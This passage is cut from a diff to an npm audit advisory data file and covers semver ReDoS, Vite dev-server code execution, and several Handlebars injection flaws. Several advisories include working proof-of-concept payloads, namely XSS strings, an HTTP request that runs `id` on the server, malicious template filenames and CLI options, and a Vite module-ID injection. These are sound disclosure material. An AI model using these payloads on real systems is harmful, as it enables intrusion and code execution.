`braceExpandMax`, while the pattern path sets `braceExpandMax: 10_000` (`src/glob.ts:528`). Ignore patterns therefore fall back to minimatch's 100_000 default. The patch above already includes this one-line change.",
+      "overview": "### Summary\n\nParsing a crafted version range containing a long sequence of `v` or `=` characters can cause excessive CPU use in `semver`. Processing time grows quadratically with input length: doubling the input length takes approximately four times as long to process.\n\n### Impact\n\nThe impact is denial of service only. Range parsing is synchronous, so a slow parse can block the Node.js event loop and delay other work in the same process.\n\n### Who is affected?\n\nApplications are affected if they pass untrusted range strings to a range-parsing API, such as `new Range()`, `validRange()`, `satisfies()`, `maxSatisfying()`, or `minSatisfying()`, without an appropriate input-length limit. This issue concerns range parsing, not APIs that only parse or compare individual versions.\n\nThe reported tests showed substantial delays for crafted strings longer than approximately 16,000 characters, including about 1.3 seconds for 32,000 characters and 5 seconds for 64,000 characters. These measurements depend on the runtime and hardware; 16,000 characters is not a guaranteed safe cutoff.\n\nApplications that only process trusted ranges, or enforce a sufficiently small range-length limit before parsing, are not exposed to this attack.\n\n### Workaround\n\nReject untrusted range strings that exceed an application-appropriate length limit before calling any range-parsing API. For applications that only need short ranges, a limit of 256 characters is one option. Choose a limit that accommodates legitimate inputs; do not truncate ranges, because truncation can change their meaning.\n\n### Fixed versions\n\nUpgrade to a patched release in your major-version line:\n\n| Major version | Fixed version | Fix |\n| --- | --- | --- |\n| 7 | 7.8.6 | [#918](https://github.com/npm/node-semver/pull/918) |\n| 6 | 6.3.2 | [#925](https://github.com/npm/node-semver/pull/925) |\n| 5 | 5.7.3 | [#927](https://github.com/npm/node-semver/pull/927) |\n\nThe fixes replace the affected regex-based comparator whitespace normalization with a scanner. The existing exported regular expressions are unchanged.",
       "reported_by": null,
-      "title": "Glob: Absolute `ignore` pattern silently bypassed when `root`/`cwd` path contains braces",
+      "title": "node-semver has Regular Expression Denial of Service (ReDoS) in range parsing",
       "metadata": null,
       "cves": [
-        "CVE-2026-144291"
+        "CVE-2026-137201"
       ],
       "access": "public",
       "severity": "moderate",
-      "module_name": "glob",
-      "vulnerable_versions": "<=14.0.5",
-      "github_advisory_id": "GHSA-c6wh-w8c3-cv3g",
-      "recommendation": "Upgrade to version 14.0.6 or later",
-      "patched_versions": ">=14.0.6",
-      "updated": "2026-12-04T21:47:58.000Z",
+      "module_name": "semver",
+      "vulnerable_versions": ">=7.0.0 <7.8.6",
+      "github_advisory_id": "GHSA-rfgr-cjwv-66j6",
+      "recommendation": "Upgrade to version 7.8.6 or later",
+      "patched_versions": ">=7.8.6",
+      "updated": "2026-12-15T21:17:04.000Z",
+      "cvss": {
+        "score": 6.2,
+        "vectorString": "CVSS:3.1/AV:L/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+      },
+      "cwe": [
+        "CWE-400",
+        "CWE-770"
+      ],
+      "url": "https://github.com/advisories/GHSA-rfgr-cjwv-66j6"
+    },
+    "1253089": {
+      "findings": [
+        {
+          "version": "6.3.1",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/npm/node-semver/security/advisories/GHSA-rfgr-cjwv-66j6\n- https://nvd.nist.gov/vuln/detail/CVE-2026-137201\n- https://github.com/npm/node-semver/pull/918\n- https://github.com/npm/node-semver/pull/925\n- https://github.com/npm/node-semver/pull/927\n- https://github.com/npm/node-semver/commit/69b305d8a243c1ae9e0982dbe67217ab2bb9474b\n- https://github.com/npm/node-semver/commit/722700169ff904de775fb1b2b09dce700ff050b8\n- https://github.com/npm/node-semver/commit/f4ed953b48d187cf373b14541f4ced5710dc7fc6\n- https://github.com/npm/node-semver/releases/tag/v5.7.3\n- https://github.com/npm/node-semver/releases/tag/v6.3.2\n- https://github.com/npm/node-semver/releases/tag/v7.8.6\n- https://github.com/advisories/GHSA-rfgr-cjwv-66j6",
+      "created": "2026-12-15T21:16:58.000Z",
+      "id": 1253089,
+      "npm_advisory_id": null,
+      "overview": "### Summary\n\nParsing a crafted version range containing a long sequence of `v` or `=` characters can cause excessive CPU use in `semver`. Processing time grows quadratically with input length: doubling the input length takes approximately four times as long to process.\n\n### Impact\n\nThe impact is denial of service only. Range parsing is synchronous, so a slow parse can block the Node.js event loop and delay other work in the same process.\n\n### Who is affected?\n\nApplications are affected if they pass untrusted range strings to a range-parsing API, such as `new Range()`, `validRange()`, `satisfies()`, `maxSatisfying()`, or `minSatisfying()`, without an appropriate input-length limit. This issue concerns range parsing, not APIs that only parse or compare individual versions.\n\nThe reported tests showed substantial delays for crafted strings longer than approximately 16,000 characters, including about 1.3 seconds for 32,000 characters and 5 seconds for 64,000 characters. These measurements depend on the runtime and hardware; 16,000 characters is not a guaranteed safe cutoff.\n\nApplications that only process trusted ranges, or enforce a sufficiently small range-length limit before parsing, are not exposed to this attack.\n\n### Workaround\n\nReject untrusted range strings that exceed an application-appropriate length limit before calling any range-parsing API. For applications that only need short ranges, a limit of 256 characters is one option. Choose a limit that accommodates legitimate inputs; do not truncate ranges, because truncation can change their meaning.\n\n### Fixed versions\n\nUpgrade to a patched release in your major-version line:\n\n| Major version | Fixed version | Fix |\n| --- | --- | --- |\n| 7 | 7.8.6 | [#918](https://github.com/npm/node-semver/pull/918) |\n| 6 | 6.3.2 | [#925](https://github.com/npm/node-semver/pull/925) |\n| 5 | 5.7.3 | [#927](https://github.com/npm/node-semver/pull/927) |\n\nThe fixes replace the affected regex-based comparator whitespace normalization with a scanner. The existing exported regular expressions are unchanged.",
+      "reported_by": null,
+      "title": "node-semver has Regular Expression Denial of Service (ReDoS) in range parsing",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-137201"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "semver",
+      "vulnerable_versions": ">=6.0.0 <6.3.2",
+      "github_advisory_id": "GHSA-rfgr-cjwv-66j6",
+      "recommendation": "Upgrade to version 6.3.2 or later",
+      "patched_versions": ">=6.3.2",
+      "updated": "2026-12-15T21:17:04.000Z",
+      "cvss": {
+        "score": 6.2,
+        "vectorString": "CVSS:3.1/AV:L/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+      },
+      "cwe": [
+        "CWE-400",
+        "CWE-770"
+      ],
+      "url": "https://github.com/advisories/GHSA-rfgr-cjwv-66j6"
+    },
+    "1253286": {
+      "findings": [
+        {
+          "version": "5.4.20",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vitejs/vite/security/advisories/GHSA-p4f5-76q4-ffq7\n- https://nvd.nist.gov/vuln/detail/CVE-2026-140097\n- https://github.com/vitejs/vite/pull/24043\n- https://github.com/vitejs/vite/pull/24044\n- https://github.com/vitejs/vite/commit/4b4291018a34d1591a6a18ab5c406d5b6a7a4ea1\n- https://github.com/vitejs/vite/commit/517affb174632db347a6a2426f12eab020277946\n- https://github.com/vitejs/vite/commit/8ef8a1b27bcd0e8e7693569f98b52b1b111025ca\n- https://github.com/vitejs/vite/commit/e5f23b60f0c46a906a60986faad88a5bd7611a15\n- https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-140097\n- https://github.com/vitejs/vite/releases/tag/v8.3.7\n- https://github.com/vitejs/vite/releases/tag/v8.2.5\n- https://github.com/vitejs/vite/releases/tag/v8.1.7\n- https://github.com/vitejs/vite/releases/tag/v7.3.8\n- https://github.com/vitejs/vite/releases/tag/v6.4.6\n- https://github.com/vitejs/vite/blob/v8.2.5/packages/vite/CHANGELOG.md\n- https://github.com/vitejs/vite/blob/v8.1.7/packages/vite/CHANGELOG.md\n- https://github.com/vitejs/vite/blob/v7.3.8/packages/vite/CHANGELOG.md\n- https://github.com/vitejs/vite/blob/v6.4.6/packages/vite/CHANGELOG.md\n- https://github.com/advisories/GHSA-p4f5-76q4-ffq7",
+      "created": "2026-12-16T17:26:37.000Z",
+      "id": 1253286,
+      "npm_advisory_id": null,
+      "overview": "### Summary\n\nBy sending an HTTP request to the dev server, a arbitrary code execution was possible.\n\n### Impact\n\nOnly apps that match the following condition are affected:\n\n- explicitly exposes the Vite dev server to the network (using `--host` or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n\n### Details\n\nVite's resolver plugin has `__vite-browser-external:<suffix>` virtual module and `__vite-optional-peer-dep:<suffix>` virtual module. These modules embedded the module ID, which is derived from the URL, without escaping. The `<suffix>` can be any value, so any code was able to be injected in those modules.\n\nSince Vite trusts the module code, there was two problems with this injection.\n\nFirst, the modules referenced by a module are allowed for the `server.fs` check. For example, if the attacker injects `import '/path/to/some-secret-file.txt'`, `/path/to/some-secret-file.txt` can be fetched.\n\nSecond, Vite uses `eval` to extract the value in the module code for `new Worker` and `import.meta.glob`. By using that functionality, the attacker can make Vite evaluate the injected code on the server. Vite prevents some module / global variables like `exports`, `require` to avoid bugs, but because this is not a security boundary, there's a bypass like `globalThis.process.getBuiltinModule`.\n\n### PoC\n\n```sh\nprintf 'CANARY-SECRET-not-valid-js\\n' > /tmp/decoy-secret.txt   # outside the project\nvite\n```\n`/tmp/decoy-secret.txt` stands in for any sensitive file outside the allow list.\n\n1. Check that the target is correctly blocked. `GET /@fs/tmp/decoy-secret.txt` returns 403 Restricted (\"outside of Vite serving allow list\").\n2. Perform the injection. Send a request carrying the crafted id (it is shown decoded. \\n are real newlines in the sent URL, percent-encoded on the wire):\n   ```\n   GET /@id/__vite-browser-external:`);}});\n   import '/@fs/tmp/decoy-secret.txt';\n   var z=new Proxy({}, {get(_, key) {throw new Error(`?import\n   ```\n   This pulls `/tmp/decoy-secret.txt` into the module graph.\n3. Extract the file. `GET /@fs/tmp/decoy-secret.txt` returns the content in the body (`CANARY-SECRET-not-valid-js`).\n\n### Notes on the fixes\n\nThe vulnerable code in v8 lives in the Rolldown binary. The code is only meant to be used by Vite and thus the report is not linked to Rolldown. Vite 8.3.7 and Vite 8.2.5 relies on the fix in Rolldown 1.2.17. Vite 8.1.7 relies on the fix in Rolldown 1.1.7.",
+      "reported_by": null,
+      "title": "Vite: Network-exposed development server permits remote code execution",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-140097"
+      ],
+      "access": "public",
+      "severity": "critical",
+      "module_name": "vite",
+      "vulnerable_versions": ">=4.0.0 <6.4.6",
+      "github_advisory_id": "GHSA-p4f5-76q4-ffq7",
+      "recommendation": "Upgrade to version 6.4.6 or later",
+      "patched_versions": ">=6.4.6",
+      "updated": "2026-12-16T17:26:42.000Z",
       "cvss": {
         "score": 0,
         "vectorString": null
       },
       "cwe": [
-        "CWE-20",
-        "CWE-693"
+        "CWE-116"
       ],
-      "url": "https://github.com/advisories/GHSA-c6wh-w8c3-cv3g"
+      "url": "https://github.com/advisories/GHSA-p4f5-76q4-ffq7"
+    },
+    "1253756": {
+      "findings": [
+        {
+          "version": "4.7.8",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-2qvq-rjwj-gvw9\n- https://nvd.nist.gov/vuln/detail/CVE-2021-23369\n- https://nvd.nist.gov/vuln/detail/CVE-2021-23383\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33916\n- https://github.com/advisories/GHSA-2qvq-rjwj-gvw9",
+      "created": "2026-03-26T22:20:51.000Z",
+      "id": 1253756,
+      "npm_advisory_id": null,
+      "overview": "## Summary\n\n`resolvePartial()` in the Handlebars runtime resolves partial names via a plain property lookup on `options.partials` without guarding against prototype-chain traversal. When `Object.prototype` has been polluted with a string value whose key matches a partial reference in a template, the polluted string is used as the partial body and rendered **without HTML escaping**, resulting in reflected or stored XSS.\n\n## Description\n\nThe root cause is in `lib/handlebars/runtime.js` inside `resolvePartial()` and `invokePartial()`:\n\n```javascript\n// Vulnerable: plain bracket access traverses Object.prototype\npartial = options.partials[options.name];\n```\n\n`hasOwnProperty` is never checked, so if `Object.prototype` has been seeded with a key whose name matches a partial reference in the template (e.g. `widget`), the lookup succeeds and the polluted string is returned. The runtime emits a prototype-access warning, but the partial is still resolved and its content is inserted into the rendered output unescaped. This contradicts the documented security model and is distinct from CVE-2021-23369 and CVE-2021-23383, which addressed data property access rather than partial template resolution.\n\n**Prerequisites for exploitation:**\n1. The target application must be vulnerable to prototype pollution (e.g. via `qs`, `minimist`, or\n   any querystring/JSON merge sink).\n2. The attacker must know or guess the name of a partial reference used in a template.\n\n## Proof of Concept\n\n```javascript\nconst Handlebars = require('handlebars');\n\n// Step 1: Prototype pollution (via qs, minimist, or another vector)\nObject.prototype.widget = '<img src=x onerror=\"alert(document.domain)\">';\n\n// Step 2: Normal template that references a partial\nconst template = Handlebars.compile('<div>Welcome! {{> widget}}</div>');\n\n// Step 3: Render — XSS payload injected unescaped\nconst output = template({});\n// Output: <div>Welcome! <img src=x onerror=\"alert(document.domain)\"></div>\n```\n\n> The runtime prints a prototype access warning claiming \"access has been denied,\" but the partial still resolves and returns the polluted value.\n\n## Workarounds\n\n- Apply `Object.freeze(Object.prototype)` early in application startup to prevent prototype  pollution. Note: this may break other libraries.\n- Use the Handlebars runtime-only build (`handlebars/runtime`), which does not compile templates  and reduces the attack surface.",
+      "reported_by": null,
+      "title": "Handlebars.js has Prototype Pollution Leading to XSS through Partial Template Injection",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-33916"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "handlebars",
+      "vulnerable_versions": ">=3.0.0 <4.7.9",
+      "github_advisory_id": "GHSA-2qvq-rjwj-gvw9",
+      "recommendation": "Upgrade to version 4.7.9 or later",
+      "patched_versions": ">=4.7.9",
+      "updated": "2026-12-21T16:42:20.000Z",
+      "cvss": {
+        "score": 4.7,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N"
+      },
+      "cwe": [
+        "CWE-79",
+        "CWE-1321"
+      ],
+      "url": "https://github.com/advisories/GHSA-2qvq-rjwj-gvw9"
+    },
+    "1253757": {
+      "findings": [
+        {
+          "version": "4.7.8",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xhpv-hc6g-r9c6\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33940\n- https://access.redhat.com/errata/RHSA-2026:10175\n- https://access.redhat.com/errata/RHSA-2026:34342\n- https://access.redhat.com/security/cve/CVE-2026-33940\n- https://bugzilla.redhat.com/show_bug.cgi?id=2452521\n- https://security.access.redhat.com/data/csaf/v2/vex/2026/cve-2026-33940.json\n- https://github.com/advisories/GHSA-xhpv-hc6g-r9c6",
+      "created": "2026-03-27T18:21:44.000Z",
+      "id": 1253757,
+      "npm_advisory_id": null,
+      "overview": "## Summary\n\nA crafted object placed in the template context can bypass all conditional guards in `resolvePartial()` and cause `invokePartial()` to return `undefined`. The Handlebars runtime then treats the unresolved partial as a source that needs to be compiled, passing the crafted object to `env.compile()`. Because the object is a valid Handlebars AST containing injected code, the generated JavaScript executes arbitrary commands on the server. The attack requires the adversary to control a value that can be returned by a dynamic partial lookup.\n\n## Description\n\nThe vulnerable code path spans two functions in `lib/handlebars/runtime.js`:\n\n**`resolvePartial()`:** A crafted object with `call: true` satisfies the first branch condition (`partial.call`) and causes an early return of the original object itself, because none of the remaining conditionals (string check, `options.partials` lookup, etc.) match a plain object. The function returns the crafted object as-is.\n\n**`invokePartial()`:** When `resolvePartial` returns a non-function object, `invokePartial` produces `undefined`. The runtime interprets `undefined` as \"partial not yet compiled\" and calls `env.compile(partial, ...)` where `partial` is the crafted AST object. The JavaScript code generator processes the AST and emits JavaScript containing the injected payload, which is then evaluated.\n\n**Minimum prerequisites:**\n1. The template uses a dynamic partial lookup: `{{> (lookup . \"key\")}}` or equivalent.\n2. The adversary can set the value of the looked-up context property to a crafted object.\n\nIn server-side rendering scenarios where templates process user-supplied context data, this enables full Remote Code Execution.\n\n## Proof of Concept\n\n```javascript\nconst Handlebars = require('handlebars');\n\nconst vulnerableTemplate = `{{> (lookup . \"payload\")}}`;\n\nconst maliciousContext = {\n  payload: {\n    call: true, // bypasses the primary resolvePartial branch\n    type: \"Program\",\n    body: [\n      {\n        type: \"MustacheStatement\",\n        depth: 0,\n        path: {\n          type: \"PathExpression\",\n          parts: [\"pop\"],\n          original: \"this.pop\",\n          // Injected code breaks out of the generated function's argument list\n          depth: \"0])),function () {console.error('VULNERABLE: object -> dynamic partial -> RCE');}()));//\",\n        },\n      },\n    ],\n  },\n};\n\nHandlebars.compile(vulnerableTemplate)(maliciousContext);\n// Prints: VULNERABLE: object -> dynamic partial -> RCE\n```\n\n## Workarounds\n\n- **Use the runtime-only build** (`require('handlebars/runtime')`). Without `compile()`,  the fallback compilation path in `invokePartial` is unreachable.\n- **Sanitize context data** before rendering: ensure no value in the context is a non-primitive  object that could be passed to a dynamic partial.\n- **Avoid dynamic partial lookups** (`{{> (lookup ...)}}`) when context data is user-controlled.",
+      "reported_by": null,
+      "title": "Handlebars.js has JavaScript Injection via AST Type Confusion when passing an object as dynamic partial",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-33940"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "handlebars",
+      "vulnerable_versions": ">=3.0.0 <=4.7.8",
+      "github_advisory_id": "GHSA-xhpv-hc6g-r9c6",
+      "recommendation": "Upgrade to version 4.7.9 or later",
+      "patched_versions": ">=4.7.9",
+      "updated": "2026-12-21T16:42:17.000Z",
+      "cvss": {
+        "score": 8.1,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H"
+      },
+      "cwe": [
+        "CWE-94",
+        "CWE-843"
+      ],
+      "url": "https://github.com/advisories/GHSA-xhpv-hc6g-r9c6"
+    },
+    "1253758": {
+      "findings": [
+        {
+          "version": "4.7.8",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-2w6w-674q-4c4q\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33937\n- https://access.redhat.com/errata/RHSA-2026:10175\n- https://access.redhat.com/errata/RHSA-2026:34342\n- https://access.redhat.com/security/cve/CVE-2026-33937\n- https://bugzilla.redhat.com/show_bug.cgi?id=2452523\n- https://security.access.redhat.com/data/csaf/v2/vex/2026/cve-2026-33937.json\n- https://github.com/advisories/GHSA-2w6w-674q-4c4q",
+      "created": "2026-03-27T18:19:58.000Z",
+      "id": 1253758,
+      "npm_advisory_id": null,
+      "overview": "## Summary\n\n`Handlebars.compile()` accepts a pre-parsed AST object in addition to a template string. The `value` field of a `NumberLiteral` AST node is emitted directly into the generated JavaScript without quoting or sanitization. An attacker who can supply a crafted AST to `compile()` can therefore inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`Handlebars.compile()` accepts either a template string or a pre-parsed AST. When an AST is supplied, the JavaScript code generator in `lib/handlebars/compiler/javascript-compiler.js` emits `NumberLiteral` values verbatim:\n\n```javascript\n// Simplified representation of the vulnerable code path:\n// NumberLiteral.value is appended to the generated code without escaping\ncompiledCode += numberLiteralNode.value;\n```\n\nBecause the value is not wrapped in quotes or otherwise sanitized, passing a string such as `{},{})) + process.getBuiltinModule('child_process').execFileSync('id').toString() //` as the `value` of a `NumberLiteral` causes the generated `eval`-ed code to break out of its intended context and execute arbitrary commands.\n\nAny endpoint that deserializes user-controlled JSON and passes the result directly to `Handlebars.compile()` is exploitable.\n\n## Proof of Concept\n\nServer-side Express application that passes `req.body.text` to `Handlebars.compile()`:\n\n\n```Javascript\nimport express from \"express\";\nimport Handlebars from \"handlebars\";\n\nconst app = express();\napp.use(express.json());\n\napp.post(\"/api/render\", (req, res) => {\n  let text = req.body.text;\n  let template = Handlebars.compile(text);\n  let result = template();\n  res.send(result);\n});\n\napp.listen(2123);\n```\n\n```\nPOST /api/render HTTP/1.1\nContent-Type: application/json\nHost: 127.0.0.1:2123\n\n{\n  \"text\": {\n    \"type\": \"Program\",\n    \"body\": [\n      {\n        \"type\": \"MustacheStatement\",\n        \"path\": {\n          \"type\": \"PathExpression\",\n          \"data\": false,\n          \"depth\": 0,\n          \"parts\": [\"lookup\"],\n          \"original\": \"lookup\",\n          \"loc\": null\n        },\n        \"params\": [\n          {\n            \"type\": \"PathExpression\",\n            \"data\": false,\n            \"depth\": 0,\n            \"parts\": [],\n            \"original\": \"this\",\n            \"loc\": null\n          },\n          {\n            \"type\": \"NumberLiteral\",\n            \"value\": \"{},{})) + process.getBuiltinModule('child_process').execFileSync('id').toString() //\",\n            \"original\": 1,\n            \"loc\": null\n          }\n        ],\n        \"escaped\": true,\n        \"strip\": { \"open\": false, \"close\": false },\n        \"loc\": null\n      }\n    ]\n  }\n}\n```\n\nThe response body will contain the output of the `id` command executed on the server.\n\n## Workarounds\n\n- **Validate input type** before calling `Handlebars.compile()`: ensure the argument is always a  `string`, never a plain object or JSON-deserialized value.\n  ```javascript\n  if (typeof templateInput !== 'string') {\n    throw new TypeError('Template must be a string');\n  }\n  ```\n- Use the Handlebars **runtime-only** build (`handlebars/runtime`) on the server if templates are  pre-compiled at build time; `compile()` will be unavailable.",
+      "reported_by": null,
+      "title": "Handlebars.js has JavaScript Injection via AST Type Confusion",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-33937"
+      ],
+      "access": "public",
+      "severity": "critical",
+      "module_name": "handlebars",
+      "vulnerable_versions": ">=3.0.0 <=4.7.8",
+      "github_advisory_id": "GHSA-2w6w-674q-4c4q",
+      "recommendation": "Upgrade to version 4.7.9 or later",
+      "patched_versions": ">=4.7.9",
+      "updated": "2026-12-21T16:42:07.000Z",
+      "cvss": {
+        "score": 9.8,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+      },
+      "cwe": [
+        "CWE-94",
+        "CWE-843"
+      ],
+      "url": "https://github.com/advisories/GHSA-2w6w-674q-4c4q"
+    },
+    "1253759": {
+      "findings": [
+        {
+          "version": "4.7.8",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xjpj-3mr7-gcpf\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33941\n- https://access.redhat.com/errata/RHSA-2026:10175\n- https://access.redhat.com/errata/RHSA-2026:34342\n- https://access.redhat.com/security/cve/CVE-2026-33941\n- https://bugzilla.redhat.com/show_bug.cgi?id=2452524\n- https://security.access.redhat.com/data/csaf/v2/vex/2026/cve-2026-33941.json\n- https://github.com/advisories/GHSA-xjpj-3mr7-gcpf",
+      "created": "2026-03-27T18:22:10.000Z",
+      "id": 1253759,
+      "npm_advisory_id": null,
+      "overview": "## Summary\n\nThe Handlebars CLI precompiler (`bin/handlebars` / `lib/precompiler.js`) concatenates user-controlled strings — template file names and several CLI options — directly into the JavaScript it emits, without any escaping or sanitization. An attacker who can influence template filenames or CLI arguments can inject arbitrary JavaScript that executes when the generated bundle is loaded in Node.js or a browser.\n\n## Description\n\n`lib/precompiler.js` generates JavaScript source by string-interpolating several values directly into the output. Four distinct injection points exist:\n\n### 1. Template name injection\n\n```javascript\n// Vulnerable code pattern\noutput += 'templates[\"' + template.name + '\"] = template(...)';\n```\n\n`template.name` is derived from the file system path. A filename containing `\"` or `'];` breaks out of the string literal and injects arbitrary JavaScript.\n\n### 2. Namespace injection (`-n` / `--namespace`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var templates = ' + opts.namespace + ' = ' + opts.namespace + ' || {};';\n```\n\n`opts.namespace` is emitted as raw JavaScript. Anything after a `;` in the value becomes an additional JavaScript statement.\n\n### 3. CommonJS path injection (`-c` / `--commonjs`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var Handlebars = require(\"' + opts.commonjs + '\");';\n```\n\n`opts.commonjs` is interpolated inside double quotes with no escaping, allowing `\"` to close the string and inject further code.\n\n### 4. AMD path injection (`-h` / `--handlebarPath`)\n\n```javascript\n// Vulnerable code pattern\noutput += \"define(['\" + opts.handlebarPath + \"handlebars.runtime'], ...)\";\n```\n\n`opts.handlebarPath` is interpolated inside single quotes, allowing `'` to close the array element.\n\nAll four injection points result in code that executes when the generated bundle is `require()`d or loaded in a browser.\n\n## Proof of Concept\n\n**Template name vector (creates a file `pwned` on disk):**\n\n```bash\nmkdir -p templates\nprintf 'Hello' > \"templates/evil'] = (function(){require(\\\"fs\\\").writeFileSync(\\\"pwned\\\",\\\"1\\\")})(); //.handlebars\"\n\nnode bin/handlebars templates -o out.js\nnode -e 'require(\"./out.js\")'  # Executes injected code, creates ./pwned\n```\n\n**Namespace vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -n \"App.ns; require('fs').writeFileSync('pwned2','1'); //\"\nnode -e 'require(\"./out.js\")'\n```\n\n**CommonJS vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -c 'handlebars\"); require(\"fs\").writeFileSync(\"pwned3\",\"1\"); //'\nnode -e 'require(\"./out.js\")'\n```\n\n**AMD vector:**\n\n```bash\nnode bin/handlebars templates -o out.js -a \\\n  -h \"'); require('fs').writeFileSync('pwned4','1'); // \"\nnode -e 'require(\"./out.js\")'\n```\n\n## Workarounds\n\n- **Validate all CLI inputs** before invoking the precompiler. Reject filenames and option values  that contain characters with JavaScript string-escaping significance (`\"`, `'`, `;`, etc.).\n- **Use a fixed, trusted namespace string** passed via a configuration file rather than  command-line arguments in automated pipelines.\n- **Run the precompiler in a sandboxed environment** (container with no write access to sensitive  paths) to limit the impact of successful exploitation.\n- **Audit template filenames** in any repository or package that is consumed by an automated  build pipeline.",
+      "reported_by": null,
+      "title": "Handlebars.js has JavaScript Injection in CLI Precompiler via Unescaped Names and Options",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-33941"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "handlebars",
+      "vulnerable_versions": "<=4.7.8",
+      "github_advisory_id": "GHSA-xjpj-3mr7-gcpf",
+      "recommendation": "Upgrade to version 4.7.9 or later",
+      "patched_versions": ">=4.7.9",
+      "updated": "2026-12-21T16:41:12.000Z",
+      "cvss": {
+        "score": 8.2,
+        "vectorString": "CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:C/C:H/I:H/A:H"
+      },
+      "cwe": [
+        "CWE-79",
+        "CWE-94",
+        "CWE-116"
+      ],
+      "url": "https://github.com/advisories/GHSA-xjpj-3mr7-gcpf"
+    },
+    "1253760": {
+      "findings": [
+        {
+          "version": "4.7.8",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xw65-4hp5-5hc7\n- https://nvd.nist.gov/vuln/detail/CVE-2026-106444\n- https://github.com/handlebars-lang/handlebars.js/pull/2185\n- https://github.com/handlebars-lang/handlebars.js/commit/609d1b11c833c9a3e00f56f2f34d22f425446725\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.10\n- https://github.com/advisories/GHSA-xw65-4hp5-5hc7",
+      "created": "2026-10-08T17:52:37.000Z",
+      "id": 1253760,
+      "npm_advisory_id": null,
+      "overview": "## Summary\n\n`Handlebars.precompile()` generates JavaScript source that is commonly embedded in browser `<script>` elements. Before the fix, static template text containing `</script>` was emitted unchanged. HTML parsers recognize `</script>` even inside a JavaScript string literal, closing the surrounding script element and allowing following attacker-controlled markup to be parsed and executed.\n\nThis affects applications that precompile attacker-controlled templates and embed the generated source directly in an HTML `<script>` element. It does not affect ordinary server-side rendering or precompiled templates delivered as external JavaScript files.\n\n## Details\n\nStatic text is serialized by `quotedString()` in `lib/handlebars/compiler/code-gen.js`. The generated JavaScript is valid, but JavaScript quoting alone does not make it safe to embed in HTML. In HTML script data, the sequence `</script>` terminates the element regardless of JavaScript string context.\n\nOn affected releases, this template:\n\n```handlebars\nsafe</script><script>alert(\"XSS\")</script><script>\n```\n\ncould produce generated source containing:\n\n```js\nreturn 'safe</script><script>alert(\"XSS\")</script><script>';\n```\n\nWhen included inline in an HTML document, the first `</script>` closes the script containing the precompiled template. The next `<script>` element is then parsed as HTML and executes.\n\n## Proof of Concept\n\n```js\nconst Handlebars = require('handlebars');\n\nconst template = 'safe</script><script>alert(\"XSS\")</script><script>';\nconst output = Handlebars.precompile(template);\n\nconsole.log(output.includes('</script>'));\n```\n\nAffected versions print `true`. Embedding `output` directly in an inline `<script>` element allows the injected script tag to be parsed by the browser.\n\n## Workarounds\n\n- Do not inline precompiled output from untrusted templates into HTML documents.\n- Serve generated precompiled templates as external JavaScript files where practical.\n\n## Credits\n\nReported by Curly-Haired-Baboon Aka Laplas",
+      "reported_by": null,
+      "title": "Handlebars: JavaScript Injection via Unsafe Inline Embedding of Precompiled Templates",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-106444"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "handlebars",
+      "vulnerable_versions": "<=4.7.9",
